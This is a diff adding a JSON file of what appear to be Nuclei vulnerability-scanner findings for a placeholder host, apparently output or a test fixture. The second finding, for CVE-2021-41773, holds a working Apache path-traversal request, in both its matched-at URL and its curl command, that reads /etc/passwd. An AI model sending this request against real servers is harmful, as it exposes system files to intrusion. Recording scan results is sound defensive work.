@@ -1,0 +1,40 @@
+[
+  {
+    "template-id": "exposed-admin-panel",
+    "info": {
+      "name": "Exposed Administrative Dashboard",
+      "author": ["projectdiscovery"],
+      "tags": ["exposure", "panel", "admin"],
+      "severity": "medium",
+      "description": "An administrative management portal is exposed without IP restriction or MFA.",
+      "classification": {
+        "cwe-id": ["CWE-200"]
+      }
+    },
+    "type": "http",
+    "host": "https://app.example.com",
+    "matched-at": "https://app.example.com/admin/login",
+    "extracted-results": ["Administration Console v4.2"],
+    "timestamp": "2026-02-10T12:00:00Z",
+    "curl-command": "curl -X GET -H 'User-Agent: Nuclei' https://app.example.com/admin/login"
+  },
+  {
+    "template-id": "cve-2021-41773",
+    "info": {
+      "name": "Apache 2.4.49 - Path Traversal & RCE",
+      "author": ["projectdiscovery"],
+      "tags": ["cve", "cve2021", "apache", "traversal"],
+      "severity": "critical",
+      "description": "Path traversal flaw in Apache HTTP Server allows remote file reading and code execution.",
+      "classification": {
+        "cve-id": ["CVE-2021-41773"],
+        "cwe-id": ["CWE-22"]
+      }
+    },
+    "type": "http",
+    "host": "https://app.example.com",
+    "matched-at": "https://app.example.com/icons/.%%32%65/.%%32%65/etc/passwd",
+    "timestamp": "2026-02-10T12:01:00Z",
+    "curl-command": "curl -X GET https://app.example.com/icons/.%%32%65/.%%32%65/etc/passwd"
+  }
+]
